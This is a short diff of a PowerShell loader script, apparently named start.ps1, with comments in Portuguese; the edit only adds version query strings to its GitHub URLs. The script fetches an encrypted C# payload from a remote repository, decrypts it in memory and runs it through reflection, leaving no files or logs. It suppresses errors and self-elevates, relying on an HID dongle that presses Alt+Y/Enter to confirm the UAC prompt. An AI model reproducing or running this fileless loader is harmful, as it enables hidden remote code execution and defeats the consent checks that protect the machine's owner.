@@ -1,8 +1,8 @@
-param([string]$BootUrl = 'https://raw.githubusercontent.com/r10sports2024-cmd/yunk-loader-updates/main/boot.dat')
+﻿param([string]$BootUrl = 'https://raw.githubusercontent.com/r10sports2024-cmd/yunk-loader-updates/main/boot.dat?v=20261223a')
 
 # start.ps1 - gatilho fileless: baixa o boot.dat (bootstrap C# criptografado), descriptografa
 # em memoria e executa. Sem arquivos .exe/.dll no disco e sem logs.
-$selfUrl = 'https://raw.githubusercontent.com/r10sports2024-cmd/yunk-loader-updates/main/start.ps1'
+$selfUrl = 'https://raw.githubusercontent.com/r10sports2024-cmd/yunk-loader-updates/main/start.ps1?v=20261223a'
 $ErrorActionPreference = 'SilentlyContinue'
 
 # Se nao estiver elevado, reabre elevado (o dongle HID confirma o UAC com Alt+Y/Enter).
@@ -38,3 +38,4 @@ $asm = [Reflection.Assembly]::Load($plain)
 $t = $asm.GetType('YunkBoot.Boot')
 $r = $t.GetMethod('Run').Invoke($null, @())
 Write-Output $r
+
